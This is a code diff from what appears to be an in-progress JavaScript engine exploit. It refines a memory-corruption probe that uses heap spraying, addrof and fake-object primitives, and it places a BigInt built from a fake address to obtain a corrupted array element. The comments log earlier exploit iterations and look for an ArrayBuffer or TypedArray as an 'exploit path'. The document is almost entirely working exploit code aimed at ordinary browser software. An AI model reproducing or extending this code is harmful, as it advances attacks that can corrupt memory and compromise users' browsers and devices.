@@ -443,20 +443,24 @@ var arw = {
     var fake_addr = container_addr.add(0x10);
     logger.debug('fake_addr=' + fake_addr);
 
-    // --- BIGINT SIZE PROBE (v41c) ---
-    // v41a OOM with 3 configs. Test ONE size per load.
-    // Known: 1-byte->number, 5-byte->object(wrong addr)
-    // Testing: 4-byte BigInt (transition point)
+    // --- OBJECT PROBE (v42) ---
+    // v41b: 4-byte BI -> c[2]=number with partial fake_addr bytes
+    // v41c: 6-byte BI -> c[2]=number, shifted AWAY from AB data
+    // v37: 5-byte BI(fake_addr) -> c[2]=OBJECT at wrong addr
+    // Key question: WHAT IS that object? If it's an AB/TypedArray -> exploit path!
+    // Using 5-byte BigInt to get c[2] as object, then deep-probing it.
 
-    logger.info('fake_addr=0x' + fake_addr.toString(16));
-    logger.info('--- BI 6-byte (0x414141414141) ---');
+    var biVal = BigInt(fake_addr.lo) + (BigInt(fake_addr.hi) << BigInt(32));
+    logger.info('fake_addr=0x' + fake_addr.toString(16) + ' biVal=' + biVal.toString());
+    logger.info('--- 5-byte BI probe ---');
+
     var corrupted = null;
     for (var att = 0; att < 5; att++) {
       try {
         var crafted = new Array(0x10000);
         var sprayLen = crafted.length - 3;
         var spray = new Array(sprayLen);
-        spray[0] = BigInt(0x414141414141);
+        spray[0] = biVal;
         spray[1] = new ArrayBuffer(0x40000);
         spray[2] = new ArrayBuffer(0x40000);
         for (var si = 3; si < sprayLen; si++) spray[si] = {};
@@ -484,33 +488,79 @@ var arw = {
     }
     if (!corrupted) throw new Error('NO FIRE');
 
-    // Check c[0], c[1], c[2]
-    for (var ci = 0; ci < 3; ci++) {
+    var cv = corrupted[2];
+    logger.info('c[2] typeof=' + typeof cv);
+
+    if (typeof cv === 'object' && cv !== null) {
+      // Basic identity
+      logger.info('isSelf=' + (cv === corrupted));
+      logger.info('isNull=' + (cv === null));
+      logger.info('isArr=' + Array.isArray(cv));
+
+      // Constructor
+      try { logger.info('ctor=' + (cv.constructor ? cv.constructor.name : 'null')); }
+      catch(e) { logger.info('ctor-err=' + e.message); }
+
+      // toString tag
+      try { logger.info('tag=' + Object.prototype.toString.call(cv)); }
+      catch(e) { logger.info('tag-err=' + e.message); }
+
+      // instanceof checks
+      try { logger.info('AB?=' + (cv instanceof ArrayBuffer)); } catch(e) {}
+      try { logger.info('DV?=' + (cv instanceof DataView)); } catch(e) {}
+      try { logger.info('Uint8?=' + (cv instanceof Uint8Array)); } catch(e) {}
+      try { logger.info('Int32?=' + (cv instanceof Int32Array)); } catch(e) {}
+      try { logger.info('Float64?=' + (cv instanceof Float64Array)); } catch(e) {}
+
+      // Properties
       try {
-        var cv = corrupted[ci];
-        var cs = 'c[' + ci + ']=' + typeof cv;
-        if (typeof cv === 'object' && cv !== null) {
-          cs += ' isSelf=' + (cv === corrupted) + ' isArr=' + Array.isArray(cv);
-          try {
-            var cva = addrof(cv)[0];
-            cs += ' addr=0x' + cva.toString(16);
-            if (cva.eq(fake_addr)) cs += ' ***FAKEOBJ!!!***';
-          } catch(e2) { cs += ' addrof-err'; }
-        } else if (typeof cv === 'number') {
-          var _cb = new ArrayBuffer(8);
-          var _cf = new Float64Array(_cb);
-          var _cu = new Uint32Array(_cb);
-          _cf[0] = cv;
-          cs += ' lo=0x' + _cu[0].toString(16) + ' hi=0x' + _cu[1].toString(16);
-          if (_cu[0] === fake_addr.lo && _cu[1] === fake_addr.hi) cs += ' ***FAKEADDR BITS***';
+        var k = Object.keys(cv);
+        logger.info('keys(' + k.length + ')=' + JSON.stringify(k.slice(0, 20)));
+      } catch(e) { logger.info('keys-err=' + e.message); }
+
+      // Specific field probes
+      try { logger.info('byteLength=' + cv.byteLength); } catch(e) {}
+      try { logger.info('length=' + cv.length); } catch(e) {}
+      try { logger.info('buffer=' + (cv.buffer ? 'yes' : 'no')); } catch(e) {}
+      try { logger.info('size=' + cv.size); } catch(e) {}
+
+      // If it's an Array, check its elements
+      if (Array.isArray(cv)) {
+        logger.info('arrLen=' + cv.length);
+        for (var ai = 0; ai < Math.min(5, cv.length); ai++) {
+          try { logger.info('  [' + ai + ']=' + typeof cv[ai]); } catch(e) {}
         }
-        logger.info(cs);
-      } catch(e3) {
-        logger.info('c[' + ci + '] ERR: ' + e3.message);
       }
+
+      // addrof
+      try {
+        var cva = addrof(cv)[0];
+        logger.info('addr=0x' + cva.toString(16));
+      } catch(e) { logger.info('addrof-err=' + e.message); }
+
+      // If it's a plain object, check if any prop holds an AB or DV
+      if (!Array.isArray(cv)) {
+        try {
+          var pd = Object.getOwnPropertyDescriptors(cv);
+          var pn = Object.keys(pd);
+          logger.info('propNames(' + pn.length + ')=' + JSON.stringify(pn.slice(0, 20)));
+          for (var pi = 0; pi < Math.min(5, pn.length); pi++) {
+            var pv = cv[pn[pi]];
+            logger.info('  ' + pn[pi] + '=' + typeof pv + (typeof pv==='object'&&pv!==null ? ' ' + Object.prototype.toString.call(pv) : ''));
+          }
+        } catch(e) { logger.info('props-err=' + e.message); }
+      }
+    } else if (typeof cv === 'number') {
+      var _cb = new ArrayBuffer(8);
+      var _cf = new Float64Array(_cb);
+      var _cu = new Uint32Array(_cb);
+      _cf[0] = cv;
+      logger.info('bits lo=0x' + _cu[0].toString(16) + ' hi=0x' + _cu[1].toString(16));
+    } else {
+      logger.info('c[2]=' + String(cv));
     }
 
-    throw new Error('v41c 6-byte BigInt probe complete');
+    throw new Error('v42 object probe complete');
   },
   view: function(addr) {
     if (addr.eq(0)) throw new Error('Empty addr');
